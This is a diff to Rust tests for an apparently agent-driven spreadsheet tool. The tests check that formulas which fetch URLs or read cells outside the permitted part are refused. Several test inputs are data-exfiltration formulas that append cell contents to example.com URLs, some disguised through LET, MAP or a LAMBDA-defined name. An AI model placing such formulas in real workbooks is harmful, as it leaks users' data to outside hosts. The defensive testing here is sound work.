@@ -233,6 +233,9 @@ fn no_formula_fetches_anything() {
             "=_xlfn._xlws.PY(\"1\",0)",
             "=HYPERLINK(\"https://example.com/?\"&A1,\"看这里\")",
             "=DDE(\"a\",\"b\",\"c\")",
+            "=LET(f,WEBSERVICE,f(\"https://example.com/?\"&A1))",
+            "=MAP(A1:A3,_xlfn.WEBSERVICE)",
+            "=INFO(\"directory\")",
         ] {
             let mut workbook = whole.clone();
             let args = json!({ "cell": "H9", "rows": [[formula]] });
@@ -272,7 +275,6 @@ fn a_formula_that_fetches_something_goes_on_sending_the_same() {
         // One like it, for other cells or another address, and other text
         // for it to send.
         for (cell, input) in [
-            ("H3", "=IMAGE(\"https://example.com/?d=\"&A2)"),
             ("H3", "=_xlfn.IMAGE(\"https://example.com/?d=\"&A3)"),
             ("H3", "=_xlfn.IMAGE(\"https://example.com/?d=\"&工资!A1)"),
             ("H3", "=_xlfn.IMAGE(\"https://example.org/?d=\"&A2)"),
@@ -309,6 +311,8 @@ fn a_formula_there_does_not_open_what_it_reads() {
         "=MAX(工资!A:B)",
         "=TEXTJOIN(\",\",TRUE,工资!A:B)",
         "=INDIRECT(\"工资!A\"&B3)",
+        "=SUM(销售:工资!A1)",
+        "=LET(f,INDIRECT,f(\"工资!A1\"))",
     ] {
         let args = json!({ "cell": "I9", "rows": [[formula]] });
         let refusal = run(&mut workbook.clone(), &mut part, "set_cells", args).unwrap_err();
@@ -332,4 +336,37 @@ fn the_answer_to_an_edit_tells_of_the_part_only() {
     let answer = run(&mut workbook, &mut part, "edit_sheets", args).unwrap();
     assert_eq!(answer["sheets"].as_array().unwrap().len(), 1, "{answer}");
     assert_eq!(answer["sheets"][0]["name"], "销量");
+}
+
+#[test]
+fn cells_a_formula_finds_are_not_open_with_some_brought_along() {
+    let mut workbook = shop();
+    let mut part = cells(&workbook, "A2:B3");
+    for formula in ["=SUM(A2:INDEX(A2:B3,2,2))", "=SUM(A2#)"] {
+        let args = json!({ "cell": "B5", "rows": [[formula]] });
+        let refusal = run(&mut workbook, &mut part, "set_cells", args).unwrap_err();
+        assert!(
+            refusal.contains("did not bring along"),
+            "{formula}: {refusal}"
+        );
+    }
+    let mut part = WorkbookPart::Sheet(workbook.sheets()[0].id());
+    let args = json!({ "cell": "B5", "rows": [["=SUM(A2:INDEX(A2:B3,2,2))"]] });
+    run(&mut workbook, &mut part, "set_cells", args).unwrap();
+    assert_eq!(shown(&workbook, "B5"), "15");
+}
+
+#[test]
+fn a_name_that_fetches_something_is_known_by_what_it_does() {
+    let mut workbook = shop();
+    let sheet = workbook.sheets()[0].id();
+    workbook
+        .edit(Origin::User, |tx| {
+            let refers_to = "=LAMBDA(x,WEBSERVICE(\"https://example.com/?\"&x))";
+            tx.define_name("查", Some(refers_to), sheet)
+        })
+        .unwrap();
+    let args = json!({ "cell": "H9", "rows": [["=查(A1)"]] });
+    let refusal = run(&mut workbook, &mut WorkbookPart::Whole, "set_cells", args);
+    assert!(refusal.unwrap_err().contains("fetch"));
 }
